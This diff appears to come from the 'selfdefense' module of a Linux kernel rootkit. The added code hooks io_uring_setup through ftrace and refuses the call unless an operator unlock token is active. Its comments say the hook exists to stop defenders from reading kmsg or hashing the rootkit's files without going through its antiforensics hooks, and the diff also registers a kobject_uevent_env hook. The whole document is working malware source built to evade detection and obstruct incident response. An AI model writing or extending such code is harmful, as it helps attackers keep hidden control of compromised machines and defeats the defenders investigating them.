@@ -7,6 +7,7 @@ Initial and poop version of singularity selfdefense.c module
 #include "../ftrace/hook_helper.h"
 #include "../include/selfdefense.h"
 #include "../include/hide_module.h"
+#include "../include/hiding_stat.h"
 
 #define PROLOGUE_SNAP  64
 #define MAX_SNAPS      512
@@ -128,7 +129,6 @@ notrace bool sd_is_hooked_symbol(const char *name)
     }
     return false;
 }
-EXPORT_SYMBOL(sd_is_hooked_symbol);
 
 static notrace const u8 *sd_find_snap(unsigned long addr, size_t size)
 {
@@ -739,6 +739,25 @@ static notrace int hook_kobject_uevent_env(struct kobject *kobj,
     return orig_kobject_uevent_env(kobj, action, envp_ext);
 }
 
+/* io_uring bypasses every ftrace syscall hook: an SQE read/write runs
+ * through ->read_iter/->write_iter, never __x64_sys_read/write. That would
+ * let a defender clear/read kmsg and hash our files without hitting the
+ * antiforensics and printk-substitution hooks. Refuse io_uring while armed;
+ * the unlock token restores it for operator cleanup.
+ *
+ * 6.8 exposes no traceable __x64_sys_io_uring_setup wrapper (only the body
+ * is in the ftrace list), so this hooks the body and therefore receives the
+ * real arguments (entries, params) — NOT a pt_regs pointer. Do not treat the
+ * first argument as regs here. */
+static asmlinkage long (*orig_io_uring_setup)(const struct pt_regs *);
+
+static notrace long hook_io_uring_setup(unsigned int entries, void *params)
+{
+    if (!nch_unlock_active())
+        return -ENOSYS;
+    return ((long (*)(unsigned int, void *))orig_io_uring_setup)(entries, params);
+}
+
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
 static struct ftrace_hook sd_hooks_core[] = {
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(5,8,0)
@@ -757,6 +776,12 @@ static struct ftrace_hook sd_hooks_core[] = {
                                      &orig_module_address),
     HOOK("find_module",              hook_find_module,
                                      &orig_find_module),
+    HOOK("kobject_uevent_env",       hook_kobject_uevent_env,
+                                     &orig_kobject_uevent_env),
+    /* 6.8 has no traceable __x64_sys_io_uring_setup wrapper: only the
+     * io_uring_setup body and the ia32 wrapper are in the ftrace list. */
+    HOOK("io_uring_setup",            hook_io_uring_setup,
+                                     &orig_io_uring_setup),
 };
 #else
 /* v8.8 (SD-3): <4.17 kprobe/kretprobe backend for sd_hooks_core.
